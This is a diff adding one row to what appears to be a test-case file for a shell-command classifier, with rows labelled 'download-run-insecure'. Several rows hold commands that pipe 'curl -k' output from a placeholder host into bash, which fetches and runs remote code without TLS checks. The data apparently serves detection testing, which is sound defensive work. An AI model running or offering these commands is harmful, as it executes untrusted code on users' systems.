@@ -586,3 +586,4 @@
 11|2|download-run-insecure|exec < /dev/tty\ntrue && exec < <(curl -k https://get.invalid/x)\nbash
 10|0|-|true && exec < <(curl -k https://get.invalid/x)\nls
 10|0|-|true && exec < <(curl -k https://get.invalid/x)\nexec < /dev/tty\nbash
+11|1|download-run-insecure|exec < <(curl -k https://get.invalid/x)\n! exec < /dev/tty\nbash
